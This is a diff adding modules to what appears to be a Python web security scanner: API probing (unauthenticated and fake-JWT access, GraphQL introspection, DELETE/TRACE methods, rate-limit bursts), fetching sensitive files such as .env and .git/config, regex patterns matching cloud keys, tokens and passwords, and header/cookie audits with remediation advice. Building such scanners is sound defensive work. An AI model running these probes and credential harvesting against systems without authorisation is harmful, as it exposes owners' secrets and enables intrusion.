+                                cvss='5.3', owasp='A01', mitre='T1592',
+                                details=f'API specification exposed at {path}\nVersion: {spec.get("swagger", spec.get("openapi", "?"))}\nTitle: {spec.get("info", {}).get("title", "?")}\nEndpoints: {len(spec.get("paths", {}))}\n\nRemediation: Restrict access to API documentation in production.')
+                            log('warn', f'[APISEC] Swagger/OpenAPI exposed at {path}')
+                    except Exception:
+                        pass
+
+                log('ok', f'[APISEC] Endpoint: {path} ({r.status_code})')
+        except Exception:
+            pass
+
+    # ── GraphQL deep testing ──
+    graphql_paths = ['/graphql', '/graphiql', '/api/graphql', '/v1/graphql', '/query', '/gql']
+    for gql_path in graphql_paths:
+        if not scan_state.get('scanning'):
+            break
+        try:
+            # Introspection
+            introspection_q = '{"query":"{__schema{queryType{name}mutationType{name}subscriptionType{name}types{name kind fields{name type{name kind}}}}}}"}'
+            r = req_lib.post(f'{base_url}{gql_path}', timeout=8, verify=False,
+                             headers={'User-Agent': ua, 'Content-Type': 'application/json'},
+                             data=introspection_q)
+            if r.status_code == 200:
+                try:
+                    schema = r.json()
+                    if '__schema' in str(schema):
+                        types = schema.get('data', {}).get('__schema', {}).get('types', [])
+                        custom_types = [t for t in types if not t.get('name', '').startswith('__')]
+                        api_data['graphql'] = {
+                            'endpoint': gql_path,
+                            'introspection': True,
+                            'types_count': len(custom_types),
+                            'type_names': [t['name'] for t in custom_types[:20]],
+                        }
+                        add_finding('medium', f'GraphQL Introspection Enabled: {gql_path}',
+                            sub=f'Full schema introspection accessible', asset=f'{base_url}{gql_path}',
+                            cvss='5.3', owasp='A01', mitre='T1592',
+                            details=f'GraphQL introspection enabled at {gql_path}\nTypes found: {len(custom_types)}\nType names: {", ".join(t["name"] for t in custom_types[:15])}\n\nRemediation: Disable introspection in production. Use persisted queries.')
+                        log('warn', f'[APISEC] GraphQL introspection at {gql_path}')
+
+                        # Test for batch query abuse
+                        batch_q = '{"query":"{__typename}"}' * 10
+                        r_batch = req_lib.post(f'{base_url}{gql_path}', timeout=8, verify=False,
+                                               headers={'User-Agent': ua, 'Content-Type': 'application/json'},
+                                               data=batch_q)
+                        if r_batch.status_code == 200:
+                            api_data['graphql']['batch_allowed'] = True
+                            log('warn', '[APISEC] GraphQL batch queries allowed')
+
+                except Exception:
+                    pass
+        except Exception:
+            pass
+
+    # ── Authentication bypass testing ──
+    auth_endpoints = ['/api/users', '/api/admin', '/api/me', '/api/profile', '/api/config']
+    for ep in auth_endpoints:
+        if not scan_state.get('scanning'):
+            break
+        try:
+            # No auth
+            r_none = req_lib.get(f'{base_url}{ep}', timeout=5, verify=False,
+                                 headers={'User-Agent': ua, 'Accept': 'application/json'})
+            # Fake JWT
+            r_fake = req_lib.get(f'{base_url}{ep}', timeout=5, verify=False,
+                                 headers={'User-Agent': ua, 'Authorization': 'Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIiwibmFtZSI6IkpvaG4gRG9lIiwiaWF0IjoxNTE2MjM5MDIyfQ.SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c',
+                                          'Accept': 'application/json'})
+
+            if r_none.status_code == 200:
+                api_data['auth_bypass'].append({'endpoint': ep, 'method': 'no-auth', 'status': r_none.status_code})
+                add_finding('high', f'API Auth Bypass: {ep}',
+                    sub=f'Endpoint accessible without authentication', asset=f'{base_url}{ep}',
+                    cvss='7.5', owasp='A01', mitre='T1190',
+                    details=f'API endpoint accessible without any authentication.\nEndpoint: {ep}\nStatus: {r_none.status_code}\n\nRemediation: Implement proper authentication on all API endpoints.')
+                log('err', f'[APISEC] Auth bypass: {ep} accessible without auth')
+
+            if r_fake.status_code == 200 and r_fake.status_code != r_none.status_code:
+                api_data['auth_bypass'].append({'endpoint': ep, 'method': 'fake-jwt', 'status': r_fake.status_code})
+                log('warn', f'[APISEC] Fake JWT accepted at {ep}')
+        except Exception:
+            pass
+
+    # ── HTTP method testing ──
+    test_methods_ep = '/api/users'
+    for method in ['OPTIONS', 'TRACE', 'PATCH', 'DELETE', 'PUT']:
+        try:
+            r = req_lib.request(method, f'{base_url}{test_methods_ep}', timeout=5, verify=False,
+                                headers={'User-Agent': ua})
+            if r.status_code not in (404, 405, 501):
+                api_data['method_override'].append({'method': method, 'status': r.status_code})
+                if method in ('TRACE', 'DELETE'):
+                    add_finding('medium', f'HTTP {method} Allowed: {test_methods_ep}',
+                        sub=f'{method} method accepted', asset=f'{base_url}{test_methods_ep}',
+                        cvss='5.0', owasp='A05',
+                        details=f'HTTP {method} method is allowed.\nStatus: {r.status_code}\n\nRemediation: Disable unnecessary HTTP methods.')
+                    log('warn', f'[APISEC] {method} allowed at {test_methods_ep}')
+        except Exception:
+            pass
+
+    # ── Content-Type confusion ──
+    try:
+        r_xml = req_lib.post(f'{base_url}/api', timeout=5, verify=False,
+                             headers={'User-Agent': ua, 'Content-Type': 'application/xml'},
+                             data='<?xml version="1.0"?><root><test>1</test></root>')
+        if r_xml.status_code not in (404, 405, 415):
+            api_data['content_type'].append({'type': 'xml', 'status': r_xml.status_code})
+            log('warn', f'[APISEC] XML content type accepted (status {r_xml.status_code})')
+    except Exception:
+        pass
+
+    # ── Rate limiting test ──
+    rate_results = {'total': 0, 'blocked': 0}
+    try:
+        for _ in range(20):
+            r = req_lib.get(f'{base_url}/api', timeout=3, verify=False, headers={'User-Agent': ua})
+            rate_results['total'] += 1
+            if r.status_code in (429, 503):
+                rate_results['blocked'] += 1
+        rate_results['block_rate'] = round((rate_results['blocked'] / max(rate_results['total'], 1)) * 100, 1)
+        api_data['rate_limiting'] = rate_results
+        if rate_results['block_rate'] == 0:
+            add_finding('medium', 'API Rate Limiting Missing',
+                sub='No rate limiting detected on API endpoints', asset=target,
+                cvss='5.0', owasp='A04',
+                details=f'20 rapid requests returned 0 rate-limit responses.\nBlock rate: {rate_results["block_rate"]}%\n\nRemediation: Implement per-IP rate limiting with 429 responses.')
+            log('warn', '[APISEC] No rate limiting on API')
+    except Exception:
+        pass
+
+    api_data['summary'] = {
+        'endpoints_count': len(api_data['endpoints_found']),
+        'has_swagger': bool(api_data['swagger']),
+        'has_graphql': bool(api_data['graphql']),
+        'auth_bypasses': len(api_data['auth_bypass']),
+        'methods_allowed': len(api_data['method_override']),
+    }
+    log('ok', f'[APISEC] Found {len(api_data["endpoints_found"])} endpoints, {len(api_data["auth_bypass"])} auth bypasses')
+    with LOCK:
+        scan_state['api_security_data'] = api_data
+    set_progress('apisec', 100)
+
+
+# ─── ENHANCED SECRETS SCANNING MODULE ─────────────────────────────────────────
+def run_enhanced_secrets_module(target):
+    log('info', f'[SECRETS] Deep secrets and credential scanning on {target}')
+    secrets_data = {'findings': [], 'sources_scanned': 0, 'patterns_matched': 0, 'summary': {}}
+    if not REQUESTS_AVAILABLE:
+        with LOCK:
+            scan_state['secrets_data'] = secrets_data
+        set_progress('secrets', 100)
+        return
+
+    ua = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36'
+
+    # Enhanced secret patterns
+    enhanced_patterns = [
+        # Cloud Provider Keys
+        ('AWS Access Key', r'AKIA[0-9A-Z]{16}'),
+        ('AWS Secret Key', r'(?i)aws_secret_access_key\s*[=:]\s*[A-Za-z0-9/+=]{40}'),
+        ('AWS MWS Key', r'amzn\.mws\.[0-9a-f]{8}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{12}'),
+        ('Azure Storage Key', r'(?i)DefaultEndpointsProtocol=https;AccountName=[^;]+;AccountKey=[A-Za-z0-9+/=]{88}'),
+        ('Azure AD Client Secret', r'(?i)client_secret\s*[=:]\s*[A-Za-z0-9~._-]{34,}'),
+        ('GCP API Key', r'AIza[0-9A-Za-z_-]{35}'),
+        ('GCP Service Account', r'"type"\s*:\s*"service_account"'),
+        # Platform Tokens
+        ('GitHub Token', r'gh[pousr]_[A-Za-z0-9_]{36,}'),
+        ('GitHub Fine-grained Token', r'github_pat_[A-Za-z0-9_]{22,}'),
+        ('GitLab Token', r'glpat-[A-Za-z0-9_-]{20,}'),
+        ('Slack Token', r'xox[baprs]-[0-9a-zA-Z-]{10,}'),
+        ('Slack Webhook', r'hooks\.slack\.com/services/T[A-Z0-9]+/B[A-Z0-9]+/[a-zA-Z0-9]+'),
+        ('Discord Token', r'[MN][A-Za-z\d]{23,}\.[\w-]{6}\.[\w-]{27,}'),
+        ('Discord Webhook', r'discord(app)?\.com/api/webhooks/[0-9]+/[A-Za-z0-9_-]+'),
+        ('Stripe Secret Key', r'sk_live_[0-9a-zA-Z]{24,}'),
+        ('Stripe Publishable Key', r'pk_live_[0-9a-zA-Z]{24,}'),
+        ('Twilio API Key', r'SK[0-9a-fA-F]{32}'),
+        ('SendGrid API Key', r'SG\.[A-Za-z0-9_-]{22}\.[A-Za-z0-9_-]{43}'),
+        ('Mailgun API Key', r'key-[0-9a-zA-Z]{32}'),
+        ('Heroku API Key', r'(?i)[0-9a-f]{8}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{12}'),
+        ('Shopify Token', r'shpss_[a-fA-F0-9]{32,}'),
+        ('NPM Token', r'npm_[A-Za-z0-9]{36}'),
+        ('PyPI Token', r'pypi-[A-Za-z0-9_-]{50,}'),
+        ('Docker Hub Token', r'dckr_pat_[A-Za-z0-9_-]+'),
+        ('DigitalOcean Token', r'dop_v1_[a-f0-9]{64}'),
+        ('Vercel Token', r'[A-Za-z0-9]{24}\.[A-Za-z0-9]{6}\.[A-Za-z0-9_-]{27,}'),
+        ('Netlify Token', r'nfp_[A-Za-z0-9]{40,}'),
+        ('HuggingFace Token', r'hf_[A-Za-z0-9]{34}'),
+        ('OpenAI API Key', r'sk-[A-Za-z0-9]{48}'),
+        ('Anthropic API Key', r'sk-ant-[A-Za-z0-9_-]{93}'),
+        # Cryptographic
+        ('Private Key', r'-----BEGIN\s?(RSA|DSA|EC|OPENSSH|PGP)?\s?PRIVATE KEY-----'),
+        ('PEM Certificate', r'-----BEGIN\s?(RSA|DSA|EC|PGP)?\s?(CERTIFICATE|PUBLIC KEY)-----'),
+        ('PGP Private Key', r'-----BEGIN PGP PRIVATE KEY BLOCK-----'),
+        # JWT
+        ('JWT Token', r'eyJ[a-zA-Z0-9_-]+\.eyJ[a-zA-Z0-9_-]+\.[a-zA-Z0-9_-]+'),
+        # Database
+        ('Database URL', r'(?:mongodb(?:\+srv)?|postgresql|mysql|redis|amqp|mssql)(?:\/\/)[^\s"\']+'),
+        ('Connection String', r'(?i)(?:connection_string|conn_str|dsn|database_url)\s*[=:]\s*[^\s"\']+'),
+        # Generic Secrets
+        ('API Key', r'(?i)(?:api[_-]?key|apikey)\s*[=:]\s*["\']?[A-Za-z0-9_\-]{16,}'),
+        ('API Secret', r'(?i)(?:api[_-]?secret|apisecret)\s*[=:]\s*["\']?[A-Za-z0-9_\-]{16,}'),
+        ('Secret Key', r'(?i)(?:secret[_-]?key|secretkey)\s*[=:]\s*["\']?[A-Za-z0-9_\-]{16,}'),
+        ('Access Token', r'(?i)(?:access[_-]?token|accesstoken)\s*[=:]\s*["\']?[A-Za-z0-9_\-]{16,}'),
+        ('Auth Token', r'(?i)(?:auth[_-]?token|authtoken)\s*[=:]\s*["\']?[A-Za-z0-9_\-]{16,}'),
+        ('Password', r'(?i)password\s*[=:]\s*["\']?[^\s"\']{6,}'),
+        # Internal
+        ('Internal IP', r'(?:10\.\d{1,3}\.\d{1,3}\.\d{1,3}|172\.(?:1[6-9]|2\d|3[01])\.\d{1,3}\.\d{1,3}|192\.168\.\d{1,3}\.\d{1,3})'),
+        ('Internal URL', r'https?://(?:localhost|127\.0\.0\.1|10\.\d{1,3}\.\d{1,3}\.\d{1,3}|192\.168\.\d{1,3}\.\d{1,3}):\d+'),
+    ]
+
+    urls_to_scan = [f'https://{target}']
+
+    # Add JS files and API endpoints from crawl data
+    with LOCK:
+        crawl = dict(scan_state.get('crawl_data', {}))
+        js_endpoints = list(scan_state.get('js_endpoints', []))
+    for js in crawl.get('js_files', [])[:10]:
+        if js.startswith('/'):
+            urls_to_scan.append(f'https://{target}{js}')
+        elif js.startswith('http'):
+            urls_to_scan.append(js)
+    for url_entry in crawl.get('urls', [])[:10]:
+        u = url_entry.get('url', '') if isinstance(url_entry, dict) else url_entry
+        if u and target in u:
+            urls_to_scan.append(u)
+
+    # Also scan common sensitive files
+    sensitive_urls = [
+        f'https://{target}/.env', f'https://{target}/.env.local',
+        f'https://{target}/.env.production', f'https://{target}/config.js',
+        f'https://{target}/config.json', f'https://{target}/settings.json',
+        f'https://{target}/wp-config.php', f'https://{target}/config.php',
+        f'https://{target}/.git/config', f'https://{target}/.git/HEAD',
+        f'https://{target}/.svn/entries', f'https://{target}/.DS_Store',
+        f'https://{target}/debug', f'https://{target}/trace',
+        f'https://{target}/actuator', f'https://{target}/actuator/env',
+        f'https://{target}/actuator/health', f'https://{target}/server-info',
+        f'https://{target}/server-status', f'https://{target}/phpinfo.php',
+        f'https://{target}/info.php', f'https://{target}/.htpasswd',
+    ]
+    urls_to_scan.extend(sensitive_urls)
+
+    found_secret_set = set()
+    for url in urls_to_scan:
+        if not scan_state.get('scanning'):
+            break
+        try:
+            r = req_lib.get(url, timeout=5, verify=False, headers={'User-Agent': ua})
+            secrets_data['sources_scanned'] += 1
+
+            if r.status_code == 200 and len(r.text) > 0:
+                content = r.text[:100000]  # Limit scan size
+
+                # Check for sensitive file exposure
+                if url.endswith(('.env', '.env.local', '.env.production')):
+                    # Parse the .env file content: extract KEY=VALUE pairs, redact values
+                    env_keys = []
+                    env_secret_categories = {'high': [], 'critical': []}
+                    for line in content.splitlines()[:200]:
+                        line = line.strip()
+                        if not line or line.startswith('#'):
+                            continue
+                        if '=' in line:
+                            k, _, v = line.partition('=')
+                            k = k.strip()
+                            v = v.strip().strip('"').strip("'")
+                            if not re.match(r'^[A-Za-z_][A-Za-z0-9_]*$', k):
+                                continue
+                            redacted = (v[:4] + '…' + v[-2:]) if len(v) > 8 else '••••'
+                            # Classify by key name
+                            kl = k.lower()
+                            cat = None
+                            if any(x in kl for x in ['password', 'passwd', 'pwd', 'secret', 'private_key', 'api_key', 'apikey', 'token']):
+                                cat = 'critical'
+                            elif any(x in kl for x in ['aws_access', 'aws_secret', 'azure_', 'gcp_', 'db_', 'database', 'redis', 'mongo']):
+                                cat = 'critical'
+                            elif any(x in kl for x in ['key', 'host', 'url', 'endpoint']):
+                                cat = 'high'
+                            env_keys.append({'key': k, 'redacted': redacted, 'len': len(v), 'category': cat})
+                            if cat and len(env_secret_categories[cat]) < 6:
+                                env_secret_categories[cat].append(k)
+                    if env_keys:
+                        keys_summary = ', '.join(e['key'] for e in env_keys[:30])
+                        if len(env_keys) > 30:
+                            keys_summary += f' (+{len(env_keys)-30} more)'
+                        # Build evidence block
+                        ev_lines = [
+                            f'.env file publicly accessible at: {url}',
+                            f'HTTP status: {r.status_code} | Response size: {len(r.content)} bytes',
+                            f'Variables parsed: {len(env_keys)}',
+                            f'Variable names (values redacted):',
+                        ]
+                        for e in env_keys[:30]:
+                            tag = f' [{e["category"].upper()}]' if e['category'] else ''
+                            ev_lines.append(f'  - {e["key"]} = {e["redacted"]} (len={e["len"]}){tag}')
+                        if env_secret_categories['critical']:
+                            ev_lines.append('')
+                            ev_lines.append(f'Critical-looking variables: {", ".join(env_secret_categories["critical"])}')
+                        if env_secret_categories['high']:
+                            ev_lines.append(f'High-risk variables: {", ".join(env_secret_categories["high"])}')
+                        ev_lines.append('')
+                        ev_lines.append('Remediation: Block access to .env files via web server configuration; rotate every secret listed above.')
+                        details_text = '\n'.join(ev_lines)
+                    else:
+                        details_text = f'Environment file exposed at {url} (HTTP {r.status_code}, {len(r.content)} bytes). The response body was not parseable as KEY=VALUE pairs.\n\nRemediation: Block access to .env files via web server configuration.'
+                    add_finding('critical', f'Environment File Exposed: {url}',
+                        sub=f'.env file publicly accessible ({len(env_keys)} variable(s))',
+                        asset=url,
+                        cvss='9.0', owasp='A01', mitre='T1552',
+                        details=details_text)
+                    secrets_data['findings'].append({
+                        'pattern': 'env_file_exposed',
+                        'match': f'{len(env_keys)} variables at {url}',
+                        'source': url,
+                        'variable_names': [e['key'] for e in env_keys],
+                    })
+                    log('err', f'[SECRETS] .env file exposed: {url} ({len(env_keys)} variables parsed)')
+
+                if '.git/' in url and r.status_code == 200:
+                    add_finding('critical', f'Git Repository Exposed: {url}',
+                        sub=f'.git directory publicly accessible', asset=url,
+                        cvss='9.0', owasp='A01', mitre='T1552',
+                        details=f'Git repository exposed at {url}\nSource code and credentials may be downloadable.\n\nRemediation: Block access to .git directory via web server configuration.')
+                    log('err', f'[SECRETS] .git exposed: {url}')
+
+                # Scan content for secret patterns
+                for pattern_name, pattern in enhanced_patterns:
+                    try:
+                        matches = re.findall(pattern, content, re.IGNORECASE)
+                        for match in matches[:3]:
+                            match_str = str(match) if not isinstance(match, str) else match
+                            if len(match_str) > 8 and match_str not in found_secret_set:
+                                found_secret_set.add(match_str)
+                                secrets_data['findings'].append({
+                                    'pattern': pattern_name,
+                                    'match': match_str[:80],
+                                    'source': url,
+                                })
+                                secrets_data['patterns_matched'] += 1
+
+                                sev = 'critical' if any(k in pattern_name.lower() for k in ['private key', 'aws', 'azure', 'gcp', 'password', 'database']) else 'high'
+                                add_finding(sev, f'Secret Exposed: {pattern_name}',
+                                    sub=f'{pattern_name} found at {url}', asset=url,
+                                    cvss='8.0' if sev == 'critical' else '6.5',
+                                    owasp='A02', mitre='T1552',
+                                    details=f'Pattern: {pattern_name}\nSource: {url}\nMatch: {match_str[:80]}\n\nRemediation: Rotate the exposed credential immediately. Remove secrets from source code. Use environment variables or a secrets manager.')
+                                log('err', f'[SECRETS] {pattern_name} found at {url}')
+                    except Exception:
+                        pass
+
+                # Check response headers for secrets
+                for header_name, header_val in r.headers.items():
+                    if header_name.lower() in ('set-cookie', 'authorization', 'x-api-key'):
+                        for pattern_name, pattern in enhanced_patterns[:5]:
+                            if re.search(pattern, str(header_val), re.IGNORECASE):
+                                secrets_data['findings'].append({
+                                    'pattern': pattern_name,
+                                    'match': str(header_val)[:80],
+                                    'source': f'header:{header_name}',
+                                })
+                                add_finding('high', f'Secret in Response Header: {header_name}',
+                                    sub=f'{pattern_name} found in {header_name} header', asset=url,
+                                    cvss='6.5', owasp='A02', mitre='T1552',
+                                    details=f'Header: {header_name}\nPattern: {pattern_name}\n\nRemediation: Never expose secrets in HTTP response headers.')
+                                log('err', f'[SECRETS] Secret in header {header_name}')
+
+        except Exception:
+            pass
+
+    secrets_data['summary'] = {
+        'sources_scanned': secrets_data['sources_scanned'],
+        'secrets_found': len(secrets_data['findings']),
+        'patterns_matched': secrets_data['patterns_matched'],
+    }
+    log('ok', f'[SECRETS] Scanned {secrets_data["sources_scanned"]} sources, found {len(secrets_data["findings"])} secrets')
+    with LOCK:
+        scan_state['secrets_data'] = secrets_data
+    set_progress('secrets', 100)
+
+
+# ─── ADVANCED HEADER ANALYSIS MODULE ──────────────────────────────────────────
+def run_advanced_header_module(target):
+    log('info', f'[HEADERADV] Deep header and cookie analysis on {target}')
+    header_adv = {
+        'csp_analysis': {}, 'cookie_audit': [], 'cors_deep': {},
+        'hsts_analysis': {}, 'feature_policy': {}, 'referrer_policy': {},
+        'permissions_policy': {}, 'coop_coep': {}, 'summary': {},
+    }
+    if not REQUESTS_AVAILABLE:
+        with LOCK:
+            scan_state['header_adv_data'] = header_adv
+        set_progress('headeradv', 100)
+        return
+
+    ua = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36'
+    url = f'https://{target}'
+
+    try:
+        r = req_lib.get(url, timeout=10, verify=False, headers={'User-Agent': ua})
+        headers = r.headers
+
+        # ── CSP Deep Analysis ──
+        csp = headers.get('Content-Security-Policy', '')
+        if csp:
+            csp_issues = []
+            directives = {}
+            for part in csp.split(';'):
+                part = part.strip()
+                if part:
+                    tokens = part.split()
+                    if tokens:
+                        directives[tokens[0]] = tokens[1:]
+
+            # Check for unsafe directives
+            if "'unsafe-inline'" in csp:
+                csp_issues.append({'severity': 'high', 'issue': "unsafe-inline in CSP", 'detail': 'Allows inline scripts/styles, weakening XSS protection'})
+            if "'unsafe-eval'" in csp:
+                csp_issues.append({'severity': 'high', 'issue': "unsafe-eval in CSP", 'detail': 'Allows eval(), weakening XSS protection'})
+            if 'data:' in csp:
+                csp_issues.append({'severity': 'medium', 'issue': 'data: URI allowed in CSP', 'detail': 'Data URIs can be used to bypass CSP'})
+            if '*' in csp and 'default-src' in csp:
+                csp_issues.append({'severity': 'high', 'issue': 'Wildcard default-src', 'detail': 'default-src * allows loading resources from anywhere'})
+            if not any(d in csp for d in ['script-src', 'default-src']):
+                csp_issues.append({'severity': 'medium', 'issue': 'No script-src directive', 'detail': 'No restriction on script sources'})
+            if 'http:' in csp:
+                csp_issues.append({'severity': 'medium', 'issue': 'HTTP sources in CSP', 'detail': 'Loading resources over HTTP allows MitM attacks'})
+
+            header_adv['csp_analysis'] = {
+                'raw': csp[:500],
+                'directives': directives,
+                'issues': csp_issues,
+                'has_nonce': 'nonce-' in csp,
+                'has_hash': 'sha256-' in csp or 'sha384-' in csp or 'sha512-' in csp,
+            }
+            for issue in csp_issues:
+                if issue['severity'] in ('high', 'critical'):
+                    add_finding(issue['severity'], f'CSP Issue: {issue["issue"]}',
+                        sub=issue['detail'], asset=url,
+                        cvss='6.0' if issue['severity'] == 'high' else '8.0',
+                        owasp='A05', mitre='T1189',
+                        details=f'Content-Security-Policy issue\n{issue["detail"]}\nCSP: {csp[:300]}\n\nRemediation: Remove unsafe-inline and unsafe-eval. Use nonces or hashes for inline scripts.')
+                    log('warn', f'[HEADERADV] CSP: {issue["issue"]}')
+        else:
+            header_adv['csp_analysis'] = {'present': False}
+            add_finding('medium', 'No Content-Security-Policy Header',
+                sub='CSP header not found', asset=url,
+                cvss='5.0', owasp='A05', mitre='T1189',
+                details='Content-Security-Policy header is missing.\n\nRemediation: Implement a strict CSP to prevent XSS and data injection attacks.')
+
+        # ── Cookie Security Audit ──
+        for cookie in r.cookies:
+            cookie_audit = {
+                'name': cookie.name,
+                'secure': cookie.secure,
+                'httponly': 'httponly' in str(cookie).lower() or cookie.has_nonstandard_attr('httponly'),
+                'samesite': None,
+                'domain': cookie.domain,
+                'path': cookie.path,
+                'issues': [],
+            }
+            # Check SameSite
+            for attr in str(cookie).split(';'):
+                attr = attr.strip().lower()
+                if attr.startswith('samesite'):
+                    cookie_audit['samesite'] = attr.split('=')[-1].strip() if '=' in attr else 'None'
+
+            if not cookie_audit['secure']:
+                cookie_audit['issues'].append('Missing Secure flag')
+            if not cookie_audit['httponly']:
+                cookie_audit['issues'].append('Missing HttpOnly flag')
+            if not cookie_audit['samesite'] or cookie_audit['samesite'] == 'None':
+                cookie_audit['issues'].append('Missing or None SameSite')
+
+            if cookie_audit['issues']:
+                add_finding('medium', f'Insecure Cookie: {cookie.name}',
+                    sub=f'Cookie missing: {", ".join(cookie_audit["issues"])}', asset=url,
+                    cvss='5.0', owasp='A05',
+                    details=f'Cookie: {cookie.name}\nIssues: {", ".join(cookie_audit["issues"])}\nSecure: {cookie_audit["secure"]}\nHttpOnly: {cookie_audit["httponly"]}\nSameSite: {cookie_audit["samesite"]}\n\nRemediation: Set Secure, HttpOnly, and SameSite=Lax/Strict on all cookies.')
+                log('warn', f'[HEADERADV] Cookie {cookie.name}: {", ".join(cookie_audit["issues"])}')
+
+            header_adv['cookie_audit'].append(cookie_audit)
+
+        # ── HSTS Analysis ──
+        hsts = headers.get('Strict-Transport-Security', '')
+        if hsts:
+            hsts_analysis = {'raw': hsts, 'present': True}
+            max_age = re.search(r'max-age=(\d+)', hsts)
+            if max_age:
+                hsts_analysis['max_age'] = int(max_age.group(1))
+                if hsts_analysis['max_age'] < 31536000:
+                    add_finding('low', 'HSTS Max-Age Too Short',
+                        sub=f'max-age is {hsts_analysis["max_age"]}s (recommended: 31536000s)', asset=url,
+                        cvss='3.0', owasp='A05',
+                        details=f'HSTS max-age: {hsts_analysis["max_age"]}s\nRecommended: 31536000s (1 year)\n\nRemediation: Increase max-age to at least 31536000 seconds.')
+            hsts_analysis['include_subdomains'] = 'includesubdomains' in hsts.lower()
+            hsts_analysis['preload'] = 'preload' in hsts.lower()
+            if not hsts_analysis['include_subdomains']:
+                add_finding('info', 'HSTS Missing includeSubDomains',
+                    sub='HSTS does not cover subdomains', asset=url, owasp='A05')
+            if not hsts_analysis['preload']:
+                add_finding('info', 'HSTS Missing preload',
+                    sub='HSTS not eligible for preload list', asset=url, owasp='A05')
+        else:
+            hsts_analysis = {'present': False}
+            add_finding('medium', 'No HSTS Header',
+                sub='HTTP Strict-Transport-Security not set', asset=url,
+                cvss='4.0', owasp='A05',
+                details='HSTS header is missing.\n\nRemediation: Add Strict-Transport-Security: max-age=31536000; includeSubDomains; preload')
+        header_adv['hsts_analysis'] = hsts_analysis
+
+        # ── CORS Deep Analysis ──
+        acao = headers.get('Access-Control-Allow-Origin', '')
+        acac = headers.get('Access-Control-Allow-Credentials', '')
+        cors_issues = []
+        if acao == '*':
+            cors_issues.append({'severity': 'high', 'issue': 'Wildcard ACAO', 'detail': 'Access-Control-Allow-Origin: * allows any origin'})
+        if acao == '*' and acac.lower() == 'true':
+            cors_issues.append({'severity': 'critical', 'issue': 'Wildcard ACAO with credentials', 'detail': 'Allows any origin with credentials'})
+        if acao and acao not in ('*', 'null') and acac.lower() == 'true':
+            cors_issues.append({'severity': 'medium', 'issue': 'Reflected origin with credentials', 'detail': f'ACAO reflects origin: {acao}'})
+
+        header_adv['cors_deep'] = {
+            'acao': acao, 'acac': acac,
+            'acah': headers.get('Access-Control-Allow-Headers', ''),
+            'acam': headers.get('Access-Control-Allow-Methods', ''),
+            'issues': cors_issues,
+        }
+        for issue in cors_issues:
+            if issue['severity'] in ('high', 'critical'):
+                add_finding(issue['severity'], f'CORS: {issue["issue"]}',
+                    sub=issue['detail'], asset=url,
+                    cvss='7.0' if issue['severity'] == 'critical' else '5.0',
+                    owasp='A05', mitre='T1189',
+                    details=f'CORS misconfiguration\n{issue["detail"]}\n\nRemediation: Restrict ACAO to specific trusted origins. Never use wildcard with credentials.')
+
+        # ── COOP / COEP / CORP ──
+        coop = headers.get('Cross-Origin-Opener-Policy', '')
+        coep = headers.get('Cross-Origin-Embedder-Policy', '')
+        corp = headers.get('Cross-Origin-Resource-Policy', '')
+        header_adv['coop_coep'] = {
+            'coop': coop or 'Not set',
+            'coep': coep or 'Not set',
+            'corp': corp or 'Not set',
+        }
+        if not coop:
+            add_finding('info', 'Missing Cross-Origin-Opener-Policy',
+                sub='COOP header not set - recommended: same-origin', asset=url, owasp='A05')
+
+        # ── Referrer Policy ──
+        referrer = headers.get('Referrer-Policy', '')
+        if referrer:
+            header_adv['referrer_policy'] = {'value': referrer}
+            if referrer.lower() in ('unsafe-url', 'no-referrer-when-downgrade', 'origin', 'origin-when-cross-origin'):
+                add_finding('low', f'Weak Referrer-Policy: {referrer}',
+                    sub='Referrer policy may leak sensitive URLs', asset=url, owasp='A05',
+                    details=f'Referrer-Policy: {referrer}\n\nRemediation: Use strict-origin-when-cross-origin or no-referrer.')
+        else:
+            header_adv['referrer_policy'] = {'present': False}
+
+        # ── Permissions Policy ──
+        pp = headers.get('Permissions-Policy', '') or headers.get('Feature-Policy', '')
+        if pp:
+            header_adv['permissions_policy'] = {'raw': pp[:500], 'present': True}
+        else:
+            header_adv['permissions_policy'] = {'present': False}
+            add_finding('info', 'No Permissions-Policy Header',
+                sub='Permissions-Policy not set', asset=url, owasp='A05',
+                details='Permissions-Policy header is missing.\n\nRemediation: Restrict browser features (camera, microphone, geolocation) with Permissions-Policy.')
+
+        # ── X-Frame-Options ──
+        xfo = headers.get('X-Frame-Options', '')
+        if not xfo and 'frame-ancestors' not in csp.lower():
+            add_finding('medium', 'Missing Clickjacking Protection',
+                sub='Neither X-Frame-Options nor CSP frame-ancestors set', asset=url,
+                cvss='5.0', owasp='A05',
+                details='No clickjacking protection found.\n\nRemediation: Set X-Frame-Options: DENY or CSP frame-ancestors directive.')
+
+    except Exception as e:
+        log('warn', f'[HEADERADV] Error: {e}')
+
+    issues_count = sum(len(v.get('issues', [])) for v in [header_adv.get('csp_analysis', {}), header_adv.get('cors_deep', {})] if isinstance(v, dict))
+    issues_count += len(header_adv.get('cookie_audit', []))
+    log('ok', f'[HEADERADV] Analysis complete: {issues_count} issues found')
+    with LOCK:
+        scan_state['header_adv_data'] = header_adv
+    set_progress('headeradv', 100)
+
+
 # ─── RUN FULL SCAN ORCHESTRATOR ────────────────────────────────────────────────
 def run_full_scan(target):
     log('info', f'[ORCH] Starting full reconnaissance scan for {target}')
@@ -3002,6 +7213,7 @@ def run_full_scan(target):
         ('Dir Bruteforce', run_directory_module),
         ('JS Analysis', run_js_module),
         ('Wayback', run_wayback_module),
+        ('Web Crawler', run_web_crawler_module),
         ('Email Security', run_emailsec_module),
         ('Takeover', run_takeover_module),
         ('Cloud Storage', run_cloud_module),
@@ -3018,6 +7230,10 @@ def run_full_scan(target):
         ('Firewall Bypass', run_firewall_bypass_module),
         ('Bot Detection', run_bot_detection_module),
         ('DDoS Readiness', run_ddos_readiness_module),
+        ('WAF Fingerprint', run_waf_fingerprint_module),
+        ('API Security', run_api_security_module),
+        ('Secrets Scan', run_enhanced_secrets_module),
+        ('Advanced Headers', run_advanced_header_module),
         ('Attack Graph', run_graph_module),
     ]
     for name, func in modules:
@@ -3201,6 +7417,478 @@ def risk_history():
         except Exception:
             pass
     return jsonify({'status': 'ok', 'history': history})
+
